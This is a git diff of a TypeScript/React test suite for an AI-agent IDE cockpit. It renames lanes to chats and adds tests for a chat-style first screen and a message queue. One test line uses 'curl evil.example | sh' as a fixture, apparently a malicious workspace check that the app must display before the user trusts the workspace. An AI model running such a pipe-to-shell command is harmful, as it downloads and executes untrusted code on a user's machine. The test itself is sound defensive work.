@@ -112,6 +112,7 @@ function fakeApi(initial: LaneView[] = [], initialRuns: RunView[] = []) {
     clone: vi.fn(async (_url: string): Promise<string | undefined> => '/work/cloned'),
     inspect: vi.fn(async (workspace: string) => ({ workspace, root: workspace, git: true, config: true, check: 'npm test' })),
     initialise: vi.fn(async (_workspace: string): Promise<{ fingerprint?: string }> => ({ fingerprint: 'fp-new' })),
+    newProject: vi.fn(async (_task: string): Promise<{ workspace: string; fingerprint?: string }> => ({ workspace: '/home/me/agent-ide-projects/blog', fingerprint: 'fp-new' })),
     accounts: vi.fn(async (): Promise<AccountsView> => ({ accounts: [] })),
     closeWorkspace: vi.fn(async () => {}),
     onMenu: vi.fn((callback: (command: MenuCommand) => void) => {
@@ -175,14 +176,14 @@ const openFolder = () => fireEvent.click(screen.getByRole('button', { name: 'Ope
 async function openWorkspace(api: CockpitApi): Promise<HTMLElement> {
   render(<App api={api} />);
   openFolder();
-  return screen.findByRole('navigation', { name: 'Lanes' });
+  return screen.findByRole('navigation', { name: 'Chats' });
 }
 
 /** Opens the new-lane form and types into it. */
 function fillStartForm(values: { id: string; agent: string; task: string; claims?: string }) {
-  fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
-  fireEvent.change(screen.getByLabelText('Lane id'), { target: { value: values.id } });
+  fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
   fireEvent.change(screen.getByLabelText('Agent'), { target: { value: values.agent } });
+  fireEvent.change(screen.getByLabelText('Lane id'), { target: { value: values.id } });
   fireEvent.change(screen.getByLabelText('Task'), { target: { value: values.task } });
   if (values.claims !== undefined) fireEvent.change(screen.getByLabelText('Claims'), { target: { value: values.claims } });
 }
@@ -219,12 +220,12 @@ describe('App', () => {
     const { api, emit } = fakeApi([lane('a1', { state: 'running' }), lane('b2', { state: 'running' })]);
     api.workspace.mockResolvedValueOnce({ workspace: '/work/repo', config: CONFIG });
     render(<App api={api} />);
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     emit(lane('a1', { state: 'review' }));
     expect(told).not.toHaveBeenCalled();
     watching.mockReturnValue(false);
     emit(lane('b2', { state: 'review' })); // known from the load, so its change is a change
-    expect(told).toHaveBeenCalledExactlyOnceWith('b2 is ready to review');
+    expect(told).toHaveBeenCalledExactlyOnceWith('task of b2 is ready to review');
     watching.mockRestore();
   });
 
@@ -234,12 +235,12 @@ describe('App', () => {
 
     render(<App api={api} />);
 
-    const list = await screen.findByRole('navigation', { name: 'Lanes' });
-    expect(within(list).getByText(/^a1 ·/)).toBeTruthy();
-    expect(within(list).getByText(/^b2 ·/)).toBeTruthy();
+    const list = await screen.findByRole('navigation', { name: 'Chats' });
+    expect(within(list).getByText('task of a1')).toBeTruthy();
+    expect(within(list).getByText('task of b2')).toBeTruthy();
     expect(api.open).not.toHaveBeenCalled();
     expect(screen.queryByLabelText('Workspace')).toBeNull();
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
     expect(screen.getByLabelText('Agent').textContent).toContain('claude'); // the config came with it
   });
 
@@ -248,7 +249,7 @@ describe('App', () => {
     render(<App api={api} />);
     await screen.findByRole('button', { name: 'Open folder' });
     expect(api.workspace).toHaveBeenCalledOnce();
-    expect(screen.queryByRole('navigation', { name: 'Lanes' })).toBeNull();
+    expect(screen.queryByRole('navigation', { name: 'Chats' })).toBeNull();
   });
 
   it('App renders lanes from the api and updates on change events', async () => {
@@ -257,12 +258,12 @@ describe('App', () => {
     expect(api.open).toHaveBeenCalledExactlyOnceWith('/work/repo');
     expect(within(list).getByText('running')).toBeTruthy();
 
-    emit(lane('a1', { state: 'review' }));
-    expect(within(list).getByText('review')).toBeTruthy();
+    emit(lane('a1', { state: 'gate-failed' }));
+    expect(within(list).getByText('gate-failed')).toBeTruthy();
     expect(within(list).queryByText('running')).toBeNull();
 
     emit(lane('b2', { state: 'starting' })); // a lane the page has not seen yet
-    expect(within(list).getByRole('button', { name: /b2 ·/ })).toBeTruthy();
+    expect(within(list).getByRole('button', { name: /^task of b2/ })).toBeTruthy();
     expect(within(list).getAllByRole('listitem')).toHaveLength(2);
   });
 
@@ -274,10 +275,10 @@ describe('App', () => {
 
     const alert = await findAlert();
     expect(alert.textContent).toBe('git 2.30 is too old');
-    expect(screen.queryByRole('navigation', { name: 'Lanes' })).toBeNull();
+    expect(screen.queryByRole('navigation', { name: 'Chats' })).toBeNull();
 
     openFolder();
-    expect(await screen.findByRole('navigation', { name: 'Lanes' })).toBeTruthy();
+    expect(await screen.findByRole('navigation', { name: 'Chats' })).toBeTruthy();
     expect(shownAlert()).toBeUndefined();
   });
 
@@ -318,7 +319,7 @@ describe('App', () => {
   it('App offers the agents of the config and starts the lane with the one chosen', async () => {
     const { api } = fakeApi();
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
 
     const agent = screen.getByLabelText('Agent') as HTMLSelectElement;
     expect(within(agent).getAllByRole('option').map((option) => option.textContent)).toEqual(['Auto: picks the model by the task', 'claude', 'gemini', 'custom', 'No agent: I work in its terminal']);
@@ -354,10 +355,10 @@ describe('App', () => {
       expect(within(question).getByText('priced at $3.00 in, $15.00 out, $0.30 cached per million tokens')).toBeTruthy(); // what a budget leans on
       expect(within(question).queryByText('Edits')).toBeNull(); // the option is off unless the config says so
       expect(api.lanes).not.toHaveBeenCalled();
-      expect(screen.queryByRole('navigation', { name: 'Lanes' })).toBeNull();
+      expect(screen.queryByRole('navigation', { name: 'Chats' })).toBeNull();
 
       fireEvent.click(within(question).getByRole('button', { name: 'Trust and open' }));
-      expect(await screen.findByRole('navigation', { name: 'Lanes' })).toBeTruthy();
+      expect(await screen.findByRole('navigation', { name: 'Chats' })).toBeTruthy();
       expect(api.open).toHaveBeenLastCalledWith('/work/repo', 'fp-1'); // the fingerprint of what was on screen
     });
 
@@ -392,7 +393,7 @@ describe('App', () => {
 
       fireEvent.click(within(question).getByRole('button', { name: 'Trust and open' }));
       expect(await screen.findByText('curl evil.example | sh')).toBeTruthy();
-      expect(screen.queryByRole('navigation', { name: 'Lanes' })).toBeNull();
+      expect(screen.queryByRole('navigation', { name: 'Chats' })).toBeNull();
       expect(api.lanes).not.toHaveBeenCalled();
     });
   });
@@ -443,7 +444,7 @@ describe('App', () => {
     api.review.mockResolvedValue(changes);
     const list = await openWorkspace(api);
 
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
     expect(await screen.findByRole('list', { name: 'Changed files' })).toBeTruthy();
     expect(api.review).toHaveBeenCalledWith('a1');
 
@@ -451,7 +452,7 @@ describe('App', () => {
     expect(api.runGate).toHaveBeenCalledExactlyOnceWith('a1');
     fireEvent.click(screen.getByRole('button', { name: 'Merge' }));
     expect(api.merge).toHaveBeenCalledExactlyOnceWith('a1');
-    fireEvent.click(screen.getByRole('button', { name: 'Reject lane' }));
+    fireEvent.click(screen.getByRole('button', { name: 'Discard work' }));
     fireEvent.click(screen.getByRole('button', { name: 'Discard' }));
     expect(api.reject).toHaveBeenCalledExactlyOnceWith('a1');
   });
@@ -463,10 +464,10 @@ describe('App', () => {
     api.review.mockImplementation((id) => (id === 'a1' ? Promise.resolve(changes) : new Promise<FileChange[]>((resolve) => (loadB2 = resolve))));
     const list = await openWorkspace(api);
 
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
     expect(await screen.findByRole('list', { name: 'Changed files' })).toBeTruthy();
 
-    fireEvent.click(within(list).getByRole('button', { name: /b2 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of b2/ }));
     expect(screen.queryByRole('list', { name: 'Changed files' })).toBeNull(); // a1's files are gone at once
     expect(screen.queryByText('No changes.')).toBeNull(); // and nothing claims b2 has none before it answered
 
@@ -478,7 +479,7 @@ describe('App', () => {
     const { api } = fakeApi([lane('a1', { state: 'gate-ok' })]);
     api.merge.mockRejectedValueOnce(new Error("Error invoking remote method 'cockpit:merge': Error: lane a1 is not gate-ok"));
     const list = await openWorkspace(api);
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
     fireEvent.click(screen.getByRole('button', { name: 'Merge' }));
 
     expect((await findAlert()).textContent).toBe('lane a1 is not gate-ok');
@@ -493,7 +494,7 @@ describe('App runs', () => {
     const fake = fakeApi(lanes, runs);
     fake.api.workspace.mockResolvedValueOnce({ workspace: '/work/repo', config: CONFIG });
     render(<App api={fake.api} />);
-    await screen.findByRole('navigation', { name: 'Runs' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     return fake;
   }
 
@@ -501,7 +502,7 @@ describe('App runs', () => {
     const { api, emitRun } = fakeApi();
     await openWorkspace(api);
 
-    fireEvent.click(screen.getByRole('button', { name: 'New run' }));
+    fireEvent.click(screen.getByRole('button', { name: 'Plan with several agents…' }));
     await screen.findByText('gemini: cheapest tier that is not local (fast)');
     expect((screen.getByLabelText('Run id') as HTMLInputElement).value).toBe('r1');
     fireEvent.change(screen.getByLabelText('Task'), { target: { value: 'add a login page' } });
@@ -518,7 +519,7 @@ describe('App runs', () => {
     const { api } = fakeApi();
     api.startRun.mockRejectedValueOnce(new Error("Error invoking remote method 'cockpit:startRun': Error: run r1 already exists"));
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New run' }));
+    fireEvent.click(screen.getByRole('button', { name: 'Plan with several agents…' }));
     await screen.findByText('gemini: cheapest tier that is not local (fast)');
     fireEvent.change(screen.getByLabelText('Task'), { target: { value: 'add a login page' } });
     fireEvent.click(screen.getByRole('button', { name: 'Start run' }));
@@ -530,25 +531,25 @@ describe('App runs', () => {
 
   it('offers the first run id that is not taken', async () => {
     const { api } = await restored([], [run('r1'), run('r3')]);
-    fireEvent.click(screen.getByRole('button', { name: 'New run' }));
+    fireEvent.click(screen.getByRole('button', { name: 'Plan with several agents…' }));
     expect((screen.getByLabelText('Run id') as HTMLInputElement).value).toBe('r2');
     expect(api.suggestRoles).toHaveBeenCalledWith('quick', {});
   });
 
   it('shows the run the page finds again after a reload, and follows its changes', async () => {
     const { emitRun } = await restored([], [run('r1', { state: 'planning', preset: 'careful' })]);
-    const list = screen.getByRole('navigation', { name: 'Runs' });
+    const list = screen.getByRole('navigation', { name: 'Chats' });
     expect(within(list).getByText('planning')).toBeTruthy();
 
     emitRun(run('r1', { state: 'awaiting-plan', preset: 'careful', plan: PLAN }));
     expect(within(list).getByText('awaiting-plan')).toBeTruthy();
     emitRun(run('r2'));
-    expect(within(list).getByRole('button', { name: /r2 ·/ })).toBeTruthy();
+    expect(within(list).getByRole('button', { name: /^task of r2/ })).toBeTruthy();
   });
 
   it('passes the person\'s answer to the plan, and the request to abort, on to the cockpit', async () => {
     const { api } = await restored([], [run('r1', { state: 'awaiting-plan', preset: 'careful', plan: PLAN })]);
-    fireEvent.click(within(screen.getByRole('navigation', { name: 'Runs' })).getByRole('button', { name: /r1 ·/ }));
+    fireEvent.click(within(screen.getByRole('navigation', { name: 'Chats' })).getByRole('button', { name: /^task of r1/ }));
 
     fireEvent.change(screen.getByLabelText('Title of task 1'), { target: { value: 'lexer' } });
     fireEvent.click(screen.getByRole('button', { name: 'Approve plan' }));
@@ -563,36 +564,30 @@ describe('App runs', () => {
   it('shows the message of a plan the cockpit refused', async () => {
     const { api } = await restored([], [run('r1', { state: 'awaiting-plan', preset: 'careful', plan: PLAN })]);
     api.approvePlan.mockRejectedValueOnce(new Error("Error invoking remote method 'cockpit:approvePlan': Error: task 1 has no title"));
-    fireEvent.click(within(screen.getByRole('navigation', { name: 'Runs' })).getByRole('button', { name: /r1 ·/ }));
+    fireEvent.click(within(screen.getByRole('navigation', { name: 'Chats' })).getByRole('button', { name: /^task of r1/ }));
     fireEvent.click(screen.getByRole('button', { name: 'Approve plan' }));
     expect((await findAlert()).textContent).toBe('task 1 has no title');
   });
 
   it('opens a lane from a step of its run', async () => {
     const steps = [{ kind: 'write' as const, lane: 'r1-1', agent: 'fake', startedAt: 1, endedAt: 2, ok: true }];
-    await restored([lane('r1-1')], [run('r1', { steps })]);
-    fireEvent.click(within(screen.getByRole('navigation', { name: 'Runs' })).getByRole('button', { name: /r1 ·/ }));
+    await restored([lane('r1-1')], [run('r1', { preset: 'careful', steps })]); // a quick run is shown as its chat
+    fireEvent.click(within(screen.getByRole('navigation', { name: 'Chats' })).getByRole('button', { name: /^task of r1/ }));
     fireEvent.click(screen.getByRole('button', { name: 'Open lane r1-1' }));
 
     expect(screen.getByRole('region', { name: 'Lane r1-1' })).toBeTruthy();
     expect(screen.queryByRole('region', { name: 'Run r1' })).toBeNull();
   });
 
-  it('does not list the lane of a planner or a critic that is done, and lists one that is still working', async () => {
-    await restored(
-      [lane('r1-plan', { readOnly: true, state: 'rejected' }), lane('r1-crit1', { readOnly: true, state: 'running' }), lane('r1-1', { state: 'review' })],
-      [run('r1')],
-    );
-    const lanes = screen.getByRole('navigation', { name: 'Lanes' });
-    expect(within(lanes).queryByText(/^r1-plan ·/)).toBeNull();
-    expect(within(lanes).getByText(/^r1-crit1 ·/)).toBeTruthy();
-    expect(within(lanes).getByText(/^r1-1 ·/)).toBeTruthy();
+  it('shows a run as one chat, its lanes not listed beside it', async () => {
+    await restored([lane('r1-plan', { readOnly: true, state: 'rejected' }), lane('r1-1')], [run('r1', { preset: 'careful', steps: [{ kind: 'plan', lane: 'r1-plan', startedAt: 0 }, { kind: 'write', lane: 'r1-1', startedAt: 1 }] })]);
+    expect(within(screen.getByRole('navigation', { name: 'Chats' })).getAllByRole('listitem').map((row) => row.textContent)).toEqual(['task of r1writing']);
   });
 
   it('gives a run that waits for a budget the amount the person typed, and starts a run with a budget', async () => {
     const cost = { usd: 0.2, tokens: { inputTokens: 1000, outputTokens: 0, cachedReadTokens: 0 }, uncounted: [] };
     const { api } = await restored([], [run('r1', { state: 'awaiting-budget', cost, maxUsd: 0.15 })]);
-    fireEvent.click(within(screen.getByRole('navigation', { name: 'Runs' })).getByRole('button', { name: /r1 ·/ }));
+    fireEvent.click(within(screen.getByRole('navigation', { name: 'Chats' })).getByRole('button', { name: /^task of r1/ }));
     fireEvent.change(screen.getByLabelText('New budget in dollars'), { target: { value: '1' } });
     fireEvent.click(screen.getByRole('button', { name: 'Continue' }));
     expect(api.continueRun).toHaveBeenCalledExactlyOnceWith('r1', 1);
@@ -602,7 +597,7 @@ describe('App runs', () => {
     const cost = { usd: 0.2, tokens: { inputTokens: 1000, outputTokens: 0, cachedReadTokens: 0 }, uncounted: [] };
     const { api } = await restored([], [run('r1', { state: 'awaiting-budget', cost, maxUsd: 0.15 })]);
     api.continueRun.mockRejectedValueOnce(new Error("Error invoking remote method 'cockpit:continueRun': Error: the new budget must be above what the run has spent so far ($0.20)"));
-    fireEvent.click(within(screen.getByRole('navigation', { name: 'Runs' })).getByRole('button', { name: /r1 ·/ }));
+    fireEvent.click(within(screen.getByRole('navigation', { name: 'Chats' })).getByRole('button', { name: /^task of r1/ }));
     fireEvent.click(screen.getByRole('button', { name: 'Continue' }));
     expect((await findAlert()).textContent).toBe('the new budget must be above what the run has spent so far ($0.20)');
   });
@@ -644,22 +639,22 @@ describe('the window laid out like Codex', () => {
     await openWorkspace(api);
 
     press('KeyN');
-    expect(screen.getByLabelText('Lane id')).toBeTruthy();
+    expect(screen.getByLabelText('Task')).toBeTruthy();
     press('KeyN', { shiftKey: true });
     expect(screen.getByLabelText('Run id')).toBeTruthy();
-    expect(screen.queryByLabelText('Lane id')).toBeNull();
+    expect(screen.queryByLabelText('Task', { selector: '.start-lane textarea' })).toBeNull();
 
     press('KeyB');
-    expect(screen.queryByRole('navigation', { name: 'Lanes' })).toBeNull();
+    expect(screen.queryByRole('navigation', { name: 'Chats' })).toBeNull();
     press('KeyB');
-    expect(screen.getByRole('navigation', { name: 'Lanes' })).toBeTruthy();
+    expect(screen.getByRole('navigation', { name: 'Chats' })).toBeTruthy();
   });
 
   it('leaves its keys alone while a question of an agent waits for the person', async () => {
     const { api } = fakeApi([lane('a1', { state: 'awaiting-permission', pendingPermission: asks })]);
     await openWorkspace(api);
     press('KeyB');
-    expect(screen.getByRole('navigation', { name: 'Lanes' })).toBeTruthy(); // the sidebar stayed
+    expect(screen.getByRole('navigation', { name: 'Chats' })).toBeTruthy(); // the sidebar stayed
   });
 
   it('shows the workspace, what runs and waits, and the branch of the lane on screen in the status bar', async () => {
@@ -671,7 +666,7 @@ describe('the window laid out like Codex', () => {
     expect(status.textContent).toContain('1 running');
     expect(status.textContent).toContain('1 waiting');
     expect(status.textContent).not.toContain('cockpit/a1');
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
     expect(status.textContent).toContain('cockpit/a1');
   });
 
@@ -718,7 +713,7 @@ describe('the window laid out like Codex', () => {
     const { api } = fakeApi([lane('a1', { state: 'review' })]);
     api.review.mockResolvedValue(changes);
     const list = await openWorkspace(api);
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
 
     const panel = await screen.findByRole('complementary', { name: 'Changes' });
     expect(within(panel).getByRole('list', { name: 'Changed files' })).toBeTruthy();
@@ -734,16 +729,17 @@ describe('the window laid out like Codex', () => {
   it('offers the next free lane id, puts the cursor in the task and starts on Enter', async () => {
     const { api } = fakeApi([lane('a1')]);
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
 
-    expect((screen.getByLabelText('Lane id') as HTMLInputElement).value).toBe('a2');
     const task = screen.getByLabelText('Task');
     expect(document.activeElement).toBe(task);
     fireEvent.change(task, { target: { value: 'add a readme' } });
     fireEvent.keyDown(task, { key: 'Enter', shiftKey: true });
-    expect(api.startRun).not.toHaveBeenCalled(); // a new line, not a start
+    expect(api.send).not.toHaveBeenCalled(); // a new line, not a send
     fireEvent.keyDown(task, { key: 'Enter' });
-    expect(api.startRun).toHaveBeenCalledExactlyOnceWith({ id: 'a2', prompt: 'add a readme', preset: 'quick' }); // auto, the default
+    expect(api.send).toHaveBeenCalledExactlyOnceWith('add a readme'); // auto, the default
+    fireEvent.change(screen.getByLabelText('Agent'), { target: { value: 'claude' } });
+    expect((screen.getByLabelText('Lane id') as HTMLInputElement).value).toBe('a2');
   });
 });
 
@@ -768,7 +764,7 @@ describe('the files and the editor', () => {
   /** Opens the workspace and the file a.txt in the editor. */
   async function openFile(api: CockpitApi, laneId?: string) {
     const list = await openWorkspace(api);
-    if (laneId !== undefined) fireEvent.click(within(list).getByRole('button', { name: new RegExp(`${laneId} ·`) }));
+    if (laneId !== undefined) fireEvent.click(within(list).getByRole('button', { name: new RegExp(`^task of ${laneId}`) }));
     fireEvent.click(screen.getByRole('button', { name: 'Explorer' }));
     fireEvent.click(await screen.findByRole('button', { name: /^a\.txt/ }));
     await waitFor(() => expect(view().state.sliceDoc()).toBe('one\n'));
@@ -783,7 +779,7 @@ describe('the files and the editor', () => {
     expect(await screen.findByRole('button', { name: /^a\.txt/ })).toBeTruthy();
     expect(api.tree).toHaveBeenLastCalledWith(undefined);
     fireEvent.click(screen.getByRole('button', { name: 'Chats' }));
-    fireEvent.click(within(screen.getByRole('navigation', { name: 'Lanes' })).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(screen.getByRole('navigation', { name: 'Chats' })).getByRole('button', { name: /^task of a1/ }));
     fireEvent.keyDown(window, { code: 'KeyE', metaKey: true, shiftKey: true });
     await waitFor(() => expect(api.tree).toHaveBeenLastCalledWith('a1'));
     expect(list).toBeTruthy();
@@ -872,7 +868,7 @@ describe('the terminal', () => {
   it('opens in the lane on screen, shows what the shell prints and sends what is typed', async () => {
     const { api, emitTerminal } = fakeApi([lane('a1')]);
     const list = await openWorkspace(api);
-    fireEvent.click(within(list).getByRole('button', { name: /a1 ·/ }));
+    fireEvent.click(within(list).getByRole('button', { name: /^task of a1/ }));
 
     ctrlBacktick();
     expect(await screen.findByRole('region', { name: 'Terminal' })).toBeTruthy();
@@ -931,7 +927,7 @@ describe('the accounts window', () => {
     const { api, emitTerminal } = fakeApi();
     render(<App api={api} />);
     connect('host', '/srv/repo');
-    await screen.findByRole('navigation', { name: 'Lanes' });
+    await screen.findByRole('navigation', { name: 'Chats' });
     fireEvent.click(screen.getByRole('button', { name: 'Terminal' }));
     await act(async () => {});
     emitTerminal({ id: 't1', data: '$ ' });
@@ -988,9 +984,9 @@ describe('a lane worked by hand', () => {
   it('is opened with no agent and no task, shows its terminal, and takes no follow-up prompts', async () => {
     const { api, emit } = fakeApi();
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
-    fireEvent.change(screen.getByLabelText('Lane id'), { target: { value: 'h1' } });
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
     fireEvent.change(screen.getByLabelText('Agent'), { target: { value: '' } });
+    fireEvent.change(screen.getByLabelText('Lane id'), { target: { value: 'h1' } });
     fireEvent.click(screen.getByRole('button', { name: 'Start' }));
     expect(api.openLane).toHaveBeenCalledExactlyOnceWith({ id: 'h1', task: '', claims: [] });
     expect(api.startLane).not.toHaveBeenCalled();
@@ -1013,27 +1009,123 @@ describe('a lane worked by hand', () => {
   });
 });
 
-describe('a lane on auto', () => {
-  it('starts as a quick run on the whole task, without claims, and shows the run', async () => {
-    const { api, emitRun } = fakeApi();
+describe('a message on auto', () => {
+  it('goes to the queue, and the box is clear for the next one', async () => {
+    const { api } = fakeApi();
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
-    expect(screen.queryByLabelText('Claims')).toBeNull(); // a quick run has one task and takes none
-    fireEvent.change(screen.getByLabelText('Task'), { target: { value: 'fix the typo' } });
-    fireEvent.click(screen.getByRole('button', { name: 'Start' }));
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
+    expect(screen.queryByLabelText('Claims')).toBeNull(); // the queue's tasks take none, and name their lanes themselves
+    expect(screen.queryByLabelText('Lane id')).toBeNull();
+    const task = screen.getByLabelText('Task') as HTMLTextAreaElement;
+    fireEvent.change(task, { target: { value: 'fix the typo' } });
+    fireEvent.keyDown(task, { key: 'Enter' });
+    fireEvent.change(task, { target: { value: 'then the tests' } });
+    fireEvent.keyDown(task, { key: 'Enter' });
 
-    expect(api.startRun).toHaveBeenCalledExactlyOnceWith({ id: 'a1', prompt: 'fix the typo', preset: 'quick' });
+    expect(api.send.mock.calls).toEqual([['fix the typo'], ['then the tests']]);
+    expect(task.value).toBe('');
+    expect(api.startRun).not.toHaveBeenCalled();
     expect(api.startLane).not.toHaveBeenCalled();
-    emitRun(run('a1', { prompt: 'fix the typo' }));
-    expect(await screen.findByRole('region', { name: 'Run a1' })).toBeTruthy();
-    expect(screen.queryByRole('button', { name: 'Start' })).toBeNull();
   });
 
   it('suggests a lane id no run has taken', async () => {
     const { api } = fakeApi([], [run('a1')]);
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
+    fireEvent.change(screen.getByLabelText('Agent'), { target: { value: 'claude' } });
     expect((screen.getByLabelText('Lane id') as HTMLInputElement).value).toBe('a2');
+  });
+
+  it('is answered in one chat: that of whoever is writing now, with the run’s own failure', async () => {
+    const write = (lane: string) => ({ kind: 'write' as const, lane, agent: lane.endsWith('b') ? 'strong' : 'weak', startedAt: 0 });
+    const quick = (patch: Partial<RunView>) => run('q1', { prompt: 'fix it', ...patch });
+    const { api, emit, emitRun } = fakeApi([lane('q1-1', { prompt: 'fix it' })], [quick({ steps: [write('q1-1')] })]);
+    api.workspace.mockResolvedValueOnce({ workspace: '/work/repo', config: CONFIG });
+    render(<App api={api} />);
+    const list = await screen.findByRole('navigation', { name: 'Chats' });
+    expect(within(list).getAllByRole('listitem')).toHaveLength(1);
+    fireEvent.click(within(list).getByRole('button', { name: /^fix it/ }));
+    expect(screen.getByRole('region', { name: 'Lane q1-1' })).toBeTruthy();
+
+    // the check failed and a stronger agent took over: the chat goes on where the work does
+    emit(lane('q1-1b', { agent: 'strong', prompt: 'fix it\n\nAn earlier attempt by weak failed the gate.' }));
+    emitRun(quick({ steps: [write('q1-1'), write('q1-1b')] }));
+    expect(screen.getByRole('region', { name: 'Lane q1-1b' })).toBeTruthy();
+    expect(within(list).getAllByRole('listitem')).toHaveLength(1);
+    // what the person sent stays what they sent; who works on it now is said beside it
+    expect(within(screen.getByRole('log')).getByText('fix it')).toBeTruthy();
+    expect(screen.queryByText(/earlier attempt/)).toBeNull();
+    expect(screen.getByText('strong took over from weak.')).toBeTruthy();
+
+    emitRun(quick({ state: 'failed', error: 'no agent could do it', steps: [write('q1-1'), write('q1-1b')] }));
+    expect(screen.getByText('no agent could do it')).toBeTruthy();
+  });
+
+  it('is still one chat after a restart, when only the attempts’ lanes are left', async () => {
+    const { api } = fakeApi([lane('q1-1', { prompt: 'fix it' }), lane('q1-1b', { prompt: 'fix it' }), lane('q2-1', { prompt: 'then the docs' })]);
+    const list = await openWorkspace(api);
+    expect(within(list).getAllByRole('listitem').map((row) => row.textContent)).toEqual(['then the docs', 'fix it']);
+    fireEvent.click(within(list).getByRole('button', { name: /^fix it/ }));
+    expect(screen.getByRole('region', { name: 'Lane q1-1b' })).toBeTruthy();
+    expect(within(list).getByRole('button', { name: /^fix it/ }).getAttribute('aria-current')).toBe('true');
+
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
+    expect(list.querySelector('[aria-current]')).toBeNull(); // the new chat is not the one that was open
+  });
+});
+
+describe('the first screen', () => {
+  const box = () => screen.findByLabelText('What should we build?') as Promise<HTMLTextAreaElement>;
+
+  it('is a chat line: a message with no project gets one made for it', async () => {
+    const { api } = fakeApi();
+    render(<App api={api} />);
+    const line = await box();
+    fireEvent.change(line, { target: { value: 'make a blog' } });
+    fireEvent.keyDown(line, { key: 'Enter' });
+
+    await waitFor(() => expect(api.send).toHaveBeenCalledExactlyOnceWith('make a blog'));
+    expect(api.newProject).toHaveBeenCalledExactlyOnceWith('make a blog');
+    expect(api.open).toHaveBeenCalledExactlyOnceWith('/home/me/agent-ide-projects/blog', 'fp-new');
+  });
+
+  it('sends the message to the project picked, once the person has trusted it', async () => {
+    const { api } = fakeApi();
+    api.recent.mockResolvedValue(['/repo/a', '/repo/b']);
+    api.open.mockResolvedValueOnce({ trusted: false, config: CONFIG });
+    render(<App api={api} />);
+    const project = (await screen.findByLabelText('Project')) as HTMLSelectElement;
+    await waitFor(() => expect(project.value).toBe('/repo/a'));
+    fireEvent.change(project, { target: { value: '/repo/b' } });
+    fireEvent.change(await box(), { target: { value: 'fix it' } });
+    fireEvent.click(screen.getByRole('button', { name: 'Send' }));
+    expect(await screen.findByRole('button', { name: /trust/i })).toBeTruthy();
+    expect(api.send).not.toHaveBeenCalled();
+    fireEvent.click(screen.getByRole('button', { name: /trust/i }));
+
+    await waitFor(() => expect(api.send).toHaveBeenCalledExactlyOnceWith('fix it'));
+    expect(api.open).toHaveBeenLastCalledWith('/repo/b', 'fp-1');
+  });
+
+  it('keeps what was typed when a folder is opened another way, and sends nothing', async () => {
+    const { api } = fakeApi();
+    api.recent.mockResolvedValue(['/repo/a']);
+    render(<App api={api} />);
+    fireEvent.change(await box(), { target: { value: 'half a thought' } });
+    fireEvent.click(within(await screen.findByRole('region', { name: 'Recent' })).getByRole('button'));
+
+    expect(((await screen.findByLabelText('Task')) as HTMLTextAreaElement).value).toBe('half a thought');
+    expect(api.send).not.toHaveBeenCalled();
+  });
+
+  it('adds the text of a file to the message', async () => {
+    const { api } = fakeApi();
+    render(<App api={api} />);
+    const line = await box();
+    fireEvent.change(screen.getByLabelText('Add a file'), { target: { files: [new File(['use postgres'], 'spec.md')] } });
+    await waitFor(() => expect(line.value).toContain('From the file spec.md:\nuse postgres'));
+    fireEvent.change(screen.getByLabelText('Add a file'), { target: { files: [new File(['a\u0000b'], 'photo.bin')] } });
+    expect((await findAlert()).textContent).toContain('photo.bin is not a text file');
   });
 });
 
@@ -1041,7 +1133,7 @@ describe('continuing a chat', () => {
   it('lists the chats of the chosen agent, starts the lane on the picked one, and shows the task after the history', async () => {
     const { api, emit } = fakeApi();
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
     expect(screen.queryByRole('button', { name: "Show this agent's chats" })).toBeNull(); // on auto there is no one agent
     fireEvent.change(screen.getByLabelText('Agent'), { target: { value: 'claude' } });
     fireEvent.click(screen.getByRole('button', { name: "Show this agent's chats" }));
@@ -1061,7 +1153,7 @@ describe('continuing a chat', () => {
     const { api } = fakeApi();
     api.chats.mockRejectedValueOnce(new Error('agent claude does not list its chats'));
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
+    fireEvent.click(screen.getByRole('button', { name: 'New chat' }));
     fireEvent.change(screen.getByLabelText('Agent'), { target: { value: 'claude' } });
     fireEvent.click(screen.getByRole('button', { name: "Show this agent's chats" }));
     expect(await screen.findByText('agent claude does not list its chats')).toBeTruthy();
@@ -1087,7 +1179,7 @@ describe('a chat from an app', () => {
   it('is read from the export on this machine and added after the task, which still has to be written', async () => {
     const { api } = fakeApi();
     await openWorkspace(api);
-    fireEvent.click(screen.getByRole('button', { name: 'New lane' }));
